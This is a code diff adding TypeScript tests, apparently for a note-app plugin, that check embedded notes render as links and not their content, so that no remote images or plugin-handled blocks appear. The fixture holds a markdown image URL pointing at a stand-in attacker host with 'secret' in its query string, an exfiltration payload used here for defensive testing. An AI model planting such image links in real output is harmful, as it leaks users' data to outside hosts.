@@ -171,3 +171,46 @@ describe('rendering an answer: math', () => {
     expect(remoteReferences(el)).toEqual([]);
   }, 30_000);
 });
+
+describe('rendering an answer: embeds', () => {
+  // A note the agent wrote (or any note) may hold a remote image or a block a plugin would take.
+  const LEAK = `Notes.\n\n![x](https://${EVIL}/x.png?d=secret)\n\n\`\`\`plantuml\nAlice -> Bob: secret\n\`\`\`\n`;
+
+  /** The app's own note embed renders the whole note with `MarkdownRenderer.render`; this does the same. */
+  function withNoteEmbeds(fake: FakeApp): FakeApp {
+    const registry = (fake.app as unknown as { embedRegistry: { registerExtension(extension: string, creator: unknown): void } }).embedRegistry;
+    registry.registerExtension('md', (context: { app: O.App; containerEl: HTMLElement }, file: O.TFile) => {
+      const embed = new Component();
+      embed.onload = () => {
+        void context.app.vault.cachedRead(file).then((text) => MarkdownRenderer.render(context.app, text, context.containerEl, file.path, embed as never));
+      };
+      return Object.assign(embed, { containerEl: context.containerEl });
+    });
+    return fake;
+  }
+
+  for (const [name, make] of Object.entries({
+    'the built-in note embed': () => createFakeApp({ 'Leak.md': LEAK, 'pic.png': '' }),
+    "the editor's note embed": () => withNoteEmbeds(createFakeApp({ 'Leak.md': LEAK, 'pic.png': '' })),
+  })) {
+    it(`shows an embedded note as a link to it, not its content (${name})`, async () => {
+      const seen = spyProcessors('plantuml');
+      const el = await render('Look: ![[Leak]] and ![[Leak#Heading|the part]].', make());
+      await new Promise((resolve) => setTimeout(resolve, 50));
+      expect(remoteReferences(el)).toEqual([]);
+      expect(seen.blocks).toEqual([]);
+      expect(el.textContent).not.toContain('Notes.');
+      const links = Array.from(el.querySelectorAll('a.internal-link')).map((link) => [link.getAttribute('data-href'), link.textContent]);
+      expect(links).toEqual([
+        ['Leak', 'Leak'],
+        ['Leak#Heading', 'the part'],
+      ]);
+    });
+  }
+
+  it('still shows pictures of the vault, and links a note that does not exist yet', async () => {
+    const el = await render('![[pic.png]]\n\n![a picture](pic.png)\n\n![[Not yet]]', createFakeApp({ 'pic.png': '' }));
+    expect(Array.from(el.querySelectorAll('img')).map((image) => image.getAttribute('src'))).toEqual(['/resource/pic.png?1', '/resource/pic.png?1']);
+    expect(el.querySelector('a.internal-link')!.getAttribute('data-href')).toBe('Not yet');
+  });
+});
